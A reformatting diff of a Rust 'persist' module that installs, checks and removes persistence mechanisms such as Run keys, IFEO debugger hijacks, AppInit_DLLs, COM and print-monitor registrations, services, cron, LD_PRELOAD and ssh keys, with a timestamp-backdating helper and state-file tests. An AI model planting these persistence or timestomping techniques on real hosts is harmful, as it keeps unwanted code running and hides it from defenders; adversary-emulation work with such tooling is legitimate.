-        "registry.com" => registry_check("HKCU", r"Software\Classes\CLSID\{00000000-0000-0000-0000-00000000umbra}\InprocServer32", ""),
-        "registry.printmonitor" => registry_check("HKLM", r"SYSTEM\CurrentControlSet\Control\Print\Monitors\umbra\1", "Driver"),
-        "registry.shell_ext" => registry_check("HKCU", r"Software\Classes\.umbra\ShellExtension\Handler", ""),
+        "registry.run" => registry_check(
+            "HKCU",
+            r"Software\Microsoft\Windows\CurrentVersion\Run",
+            name,
+        ),
+        "registry.runonce" => registry_check(
+            "HKCU",
+            r"Software\Microsoft\Windows\CurrentVersion\RunOnce",
+            name,
+        ),
+        "registry.explorer_run" => registry_check(
+            "HKCU",
+            r"Software\Microsoft\Windows\CurrentVersion\Explorer\Run",
+            name,
+        ),
+        "registry.winlogon" => registry_check(
+            "HKLM",
+            r"Software\Microsoft\Windows NT\CurrentVersion\Winlogon",
+            "Userinit",
+        ),
+        "registry.ifeo" => registry_check(
+            "HKLM",
+            r"Software\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\explorer.exe",
+            "Debugger",
+        ),
+        "registry.appinit" => registry_check(
+            "HKLM",
+            r"Software\Microsoft\Windows NT\CurrentVersion\Windows",
+            "AppInit_DLLs",
+        ),
+        "registry.com" => registry_check(
+            "HKCU",
+            r"Software\Classes\CLSID\{00000000-0000-0000-0000-00000000umbra}\InprocServer32",
+            "",
+        ),
+        "registry.printmonitor" => registry_check(
+            "HKLM",
+            r"SYSTEM\CurrentControlSet\Control\Print\Monitors\umbra\1",
+            "Driver",
+        ),
+        "registry.shell_ext" => registry_check(
+            "HKCU",
+            r"Software\Classes\.umbra\ShellExtension\Handler",
+            "",
+        ),
         "schtasks" | "taskxml" => {
             let output = run(&format!("schtasks /Query /TN \"{location}\""));
             let lowered = output.to_lowercase();
             if lowered.contains("error") || lowered.contains("not exist") {
-                Ok(("broken".to_string(), "the scheduled task is gone".to_string()))
+                Ok((
+                    "broken".to_string(),
+                    "the scheduled task is gone".to_string(),
+                ))
             } else {
-                Ok(("installed".to_string(), "the scheduled task is there".to_string()))
+                Ok((
+                    "installed".to_string(),
+                    "the scheduled task is there".to_string(),
+                ))
             }
         }
         "service" => {
@@ -1888,13 +2356,19 @@ fn verify_technique(
             if path.exists() {
                 Ok(("installed".to_string(), path.display().to_string()))
             } else {
-                Ok(("broken".to_string(), "the file in the startup folder is gone".to_string()))
+                Ok((
+                    "broken".to_string(),
+                    "the file in the startup folder is gone".to_string(),
+                ))
             }
         }
         "bcdedit" => {
             let output = run("bcdedit /enum {current}");
             if output.contains(binary) {
-                Ok(("installed".to_string(), "the boot entry is there".to_string()))
+                Ok((
+                    "installed".to_string(),
+                    "the boot entry is there".to_string(),
+                ))
             } else {
                 Ok(("broken".to_string(), "the boot entry is gone".to_string()))
             }
@@ -1943,9 +2417,15 @@ fn verify_technique(
         "cron.user" => {
             let output = run("crontab -l");
             if output.contains(binary) {
-                Ok(("installed".to_string(), "the crontab holds the entry".to_string()))
+                Ok((
+                    "installed".to_string(),
+                    "the crontab holds the entry".to_string(),
+                ))
             } else {
-                Ok(("broken".to_string(), "the crontab entry is gone".to_string()))
+                Ok((
+                    "broken".to_string(),
+                    "the crontab entry is gone".to_string(),
+                ))
             }
         }
         "cron.d" | "rc.local" | "init.d" | "profile" | "profile.env" | "ld_preload"
@@ -2000,10 +2480,7 @@ fn verify_technique(
             if path.exists() {
                 Ok(("installed".to_string(), path.display().to_string()))
             } else {
-                Ok((
-                    "broken".to_string(),
-                    "the module is gone".to_string(),
-                ))
+                Ok(("broken".to_string(), "the module is gone".to_string()))
             }
         }
         "ssh.authorized_keys" => {
@@ -2117,7 +2594,12 @@ fn kernel_release() -> String {
 fn startup_dir() -> PathBuf {
     if cfg!(target_os = "windows") {
         let appdata = std::env::var("APPDATA").unwrap_or_default();
-        PathBuf::from(appdata).join("Microsoft").join("Windows").join("Start Menu").join("Programs").join("Startup")
+        PathBuf::from(appdata)
+            .join("Microsoft")
+            .join("Windows")
+            .join("Start Menu")
+            .join("Programs")
+            .join("Startup")
     } else {
         home().join(".config").join("autostart")
     }
@@ -2136,7 +2618,12 @@ fn is_admin() -> bool {
             .arg("-u")
             .output()
             .ok()
-            .and_then(|out| String::from_utf8_lossy(&out.stdout).trim().parse::<u32>().ok())
+            .and_then(|out| {
+                String::from_utf8_lossy(&out.stdout)
+                    .trim()
+                    .parse::<u32>()
+                    .ok()
+            })
             .map(|uid| uid == 0)
             .unwrap_or(false)
     }
@@ -2193,9 +2680,21 @@ pub fn set_older_timestamp(path: &Path) -> Result<(), String> {
 
 /// Run a command and return its output.
 fn run(command: &str) -> String {
-    let shell = if cfg!(target_os = "windows") { "cmd.exe" } else { "/bin/sh" };
-    let flag = if cfg!(target_os = "windows") { "/C" } else { "-c" };
-    match std::process::Command::new(shell).arg(flag).arg(command).output() {
+    let shell = if cfg!(target_os = "windows") {
+        "cmd.exe"
+    } else {
+        "/bin/sh"
+    };
+    let flag = if cfg!(target_os = "windows") {
+        "/C"
+    } else {
+        "-c"
+    };
+    match std::process::Command::new(shell)
+        .arg(flag)
+        .arg(command)
+        .output()
+    {
         Ok(out) => {
             let text = String::from_utf8_lossy(&out.stdout);
             let text = text.trim().to_string();
@@ -2221,9 +2720,19 @@ fn run(command: &str) -> String {
 
 /// Write a registry value.
 #[cfg(windows)]
-fn registry_set(hive: &str, key: &str, value: &str, data: &str) -> Result<(String, String), String> {
-    let handle = win::open_key(hive, key, win::KEY_SET_VALUE | win::KEY_CREATE_SUB_KEY, true)
-        .map_err(|e| format!("{key}: {e}"))?;
+fn registry_set(
+    hive: &str,
+    key: &str,
+    value: &str,
+    data: &str,
+) -> Result<(String, String), String> {
+    let handle = win::open_key(
+        hive,
+        key,
+        win::KEY_SET_VALUE | win::KEY_CREATE_SUB_KEY,
+        true,
+    )
+    .map_err(|e| format!("{key}: {e}"))?;
     let text = format!("{data}\0");
     let wide: Vec<u16> = text.encode_utf16().collect();
     let bytes: Vec<u8> = wide.iter().flat_map(|w| w.to_le_bytes()).collect();
@@ -2248,8 +2757,8 @@ fn registry_set(hive: &str, key: &str, value: &str, data: &str) -> Result<(Strin
 /// Delete a registry value.
 #[cfg(windows)]
 fn registry_del(hive: &str, key: &str, value: &str) -> Result<Vec<String>, String> {
-    let handle = win::open_key(hive, key, win::KEY_SET_VALUE, false)
-        .map_err(|e| format!("{key}: {e}"))?;
+    let handle =
+        win::open_key(hive, key, win::KEY_SET_VALUE, false).map_err(|e| format!("{key}: {e}"))?;
     let name: Vec<u16> = value.encode_utf16().chain(std::iter::once(0)).collect();
     let status = unsafe { win::RegDeleteValueW(handle, name.as_ptr()) };
     unsafe { win::RegCloseKey(handle) };
@@ -2262,8 +2771,8 @@ fn registry_del(hive: &str, key: &str, value: &str) -> Result<Vec<String>, Strin
 /// Read a registry value back.
 #[cfg(windows)]
 fn registry_check(hive: &str, key: &str, value: &str) -> Result<(String, String), String> {
-    let handle = win::open_key(hive, key, win::KEY_QUERY_VALUE, false)
-        .map_err(|e| format!("{key}: {e}"))?;
+    let handle =
+        win::open_key(hive, key, win::KEY_QUERY_VALUE, false).map_err(|e| format!("{key}: {e}"))?;
     let name: Vec<u16> = value.encode_utf16().chain(std::iter::once(0)).collect();
     let mut kind: u32 = 0;
     let mut size: u32 = 0;
@@ -2294,7 +2803,10 @@ fn registry_check(hive: &str, key: &str, value: &str) -> Result<(String, String)
     };
     unsafe { win::RegCloseKey(handle) };
     if status != 0 {
-        return Ok(("broken".to_string(), "the value could not be read".to_string()));
+        return Ok((
+            "broken".to_string(),
+            "the value could not be read".to_string(),
+        ));
     }
     let words: Vec<u16> = data
         .chunks_exact(2)
@@ -2307,7 +2819,12 @@ fn registry_check(hive: &str, key: &str, value: &str) -> Result<(String, String)
 
 /// The registry is a Windows capability.
 #[cfg(not(windows))]
-fn registry_set(_hive: &str, _key: &str, _value: &str, _data: &str) -> Result<(String, String), String> {
+fn registry_set(
+    _hive: &str,
+    _key: &str,
+    _value: &str,
+    _data: &str,
+) -> Result<(String, String), String> {
     Err("the registry is a Windows capability".to_string())
 }
 
@@ -2326,9 +2843,17 @@ fn registry_check(_hive: &str, _key: &str, _value: &str) -> Result<(String, Stri
 /// Install a Windows service.
 #[cfg(windows)]
 fn install_service(service: &str, display: &str, binary: &str) -> Result<String, String> {
-    let manager = unsafe { win::OpenSCManagerW(std::ptr::null(), std::ptr::null(), win::SC_MANAGER_ALL_ACCESS) };
+    let manager = unsafe {
+        win::OpenSCManagerW(
+            std::ptr::null(),
+            std::ptr::null(),
+            win::SC_MANAGER_ALL_ACCESS,
+        )
+    };
     if manager.is_null() {
-        return Err("the service control manager could not be opened (administrator rights?)".to_string());
+        return Err(
+            "the service control manager could not be opened (administrator rights?)".to_string(),
+        );
     }
     let name: Vec<u16> = service.encode_utf16().chain(std::iter::once(0)).collect();
     let title: Vec<u16> = display.encode_utf16().chain(std::iter::once(0)).collect();
@@ -2362,9 +2887,17 @@ fn install_service(service: &str, display: &str, binary: &str) -> Result<String,
 /// Remove a Windows service.
 #[cfg(windows)]
 fn remove_service(service: &str) -> Result<Vec<String>, String> {
-    let manager = unsafe { win::OpenSCManagerW(std::ptr::null(), std::ptr::null(), win::SC_MANAGER_ALL_ACCESS) };
+    let manager = unsafe {
+        win::OpenSCManagerW(
+            std::ptr::null(),
+            std::ptr::null(),
+            win::SC_MANAGER_ALL_ACCESS,
+        )
+    };
     if manager.is_null() {
-        return Err("the service control manager could not be opened (administrator rights?)".to_string());
+        return Err(
+            "the service control manager could not be opened (administrator rights?)".to_string(),
+        );
     }
     let name: Vec<u16> = service.encode_utf16().chain(std::iter::once(0)).collect();
     let handle = unsafe { win::OpenServiceW(manager, name.as_ptr(), win::SERVICE_ALL_ACCESS) };
@@ -2425,11 +2958,7 @@ mod win {
 
     #[link(name = "advapi32")]
     extern "system" {
-        pub fn OpenProcessToken(
-            process: HANDLE,
-            access: DWORD,
-            token: *mut HANDLE,
-        ) -> BOOL;
+        pub fn OpenProcessToken(process: HANDLE, access: DWORD, token: *mut HANDLE) -> BOOL;
         pub fn GetTokenInformation(
             token: HANDLE,
             class: i32,
@@ -2494,16 +3023,8 @@ mod win {
             account: *const u16,
             password: *const u16,
         ) -> SC_HANDLE;
-        pub fn OpenServiceW(
-            manager: SC_HANDLE,
-            name: *const u16,
-            access: DWORD,
-        ) -> SC_HANDLE;
-        pub fn StartServiceW(
-            service: SC_HANDLE,
-            argc: DWORD,
-            argv: *const *const u16,
-        ) -> BOOL;
+        pub fn OpenServiceW(manager: SC_HANDLE, name: *const u16, access: DWORD) -> SC_HANDLE;
+        pub fn StartServiceW(service: SC_HANDLE, argc: DWORD, argv: *const *const u16) -> BOOL;
         pub fn DeleteService(service: SC_HANDLE) -> BOOL;
         pub fn CloseServiceHandle(handle: SC_HANDLE) -> BOOL;
     }
@@ -2742,7 +3263,10 @@ mod tests {
                 before,
                 "{name}: the kept copy is not the bytes that were there"
             );
-            assert!(!path.exists(), "{name}: the corrupt file is still in the way");
+            assert!(
+                !path.exists(),
+                "{name}: the corrupt file is still in the way"
+            );
         }
     }
 
@@ -2770,7 +3294,10 @@ mod tests {
             // `expect_err` would have to print the report, and the report is
             // not Debug; more to the point, the failure mode worth naming here
             // is "it returned a report at all", so the panic says that.
-            Ok(report) => panic!("a corrupt record was reported as a clean host: {}", report.text),
+            Ok(report) => panic!(
+                "a corrupt record was reported as a clean host: {}",
+                report.text
+            ),
         };
         assert!(
             !err.contains("nothing was installed"),
@@ -2805,7 +3332,10 @@ mod tests {
         fields.insert("something".to_string(), upk::u(1));
         fs::write(&path, upk::encode(&Value::Map(fields)).unwrap()).expect("the write");
         let err = read_state_at(&path).expect_err("a map without entries is not a state file");
-        assert!(format!("{err}").contains("entries"), "the message says why: {err}");
+        assert!(
+            format!("{err}").contains("entries"),
+            "the message says why: {err}"
+        );
     }
 
     #[test]
@@ -2816,10 +3346,16 @@ mod tests {
         let path = dir.state();
         fs::create_dir_all(path.parent().unwrap()).expect("the directory");
         let mut fields = std::collections::BTreeMap::new();
-        fields.insert("entries".to_string(), upk::arr(vec![upk::s("registry.run")]));
+        fields.insert(
+            "entries".to_string(),
+            upk::arr(vec![upk::s("registry.run")]),
+        );
         fs::write(&path, upk::encode(&Value::Map(fields)).unwrap()).expect("the write");
         let err = read_state_at(&path).expect_err("a string is not an entry");
-        assert!(format!("{err}").contains("not a map"), "the message says why: {err}");
+        assert!(
+            format!("{err}").contains("not a map"),
+            "the message says why: {err}"
+        );
     }
 
     #[test]
@@ -2841,7 +3377,10 @@ mod tests {
             StateLock::acquire(&path).is_ok(),
             "the lock was not released when its holder went away"
         );
-        assert!(!lock_path(&path).exists(), "the lock file outlived its holder");
+        assert!(
+            !lock_path(&path).exists(),
+            "the lock file outlived its holder"
+        );
     }
 
     #[test]
@@ -2941,7 +3480,10 @@ mod tests {
 
         let err = save_entries_at(&dir.state(), &[entry("registry.run")])
             .expect_err("the write must not follow the link");
-        assert!(err.contains("symbolic link"), "the message says what happened: {err}");
+        assert!(
+            err.contains("symbolic link"),
+            "the message says what happened: {err}"
+        );
         assert!(
             !elsewhere.join(STATE_FILE).exists(),
             "the write landed in the directory the link pointed at"
@@ -2976,7 +3518,10 @@ mod tests {
         fs::create_dir_all(temporary_path(&path)).expect("the blocked temporary path");
 
         let err = save_entries_at(&path, &[entry("startup")]).expect_err("the write must fail");
-        assert!(err.starts_with("persist:"), "the error names the module: {err}");
+        assert!(
+            err.starts_with("persist:"),
+            "the error names the module: {err}"
+        );
 
         let after = fs::read(&path).expect("the old file is still there");
         assert_eq!(before, after, "a failed write changed the state file");
@@ -3014,7 +3559,11 @@ mod tests {
         fs::write(temporary_path(&path), &good[..good.len() / 3]).expect("the crash debris");
 
         let read = read_state_at(&path).expect("the read");
-        assert_eq!(read.len(), 2, "the interrupted write changed what is recorded");
+        assert_eq!(
+            read.len(),
+            2,
+            "the interrupted write changed what is recorded"
+        );
         assert_eq!(read[0].technique, "registry.run");
         assert_eq!(read[1].technique, "startup");
     }
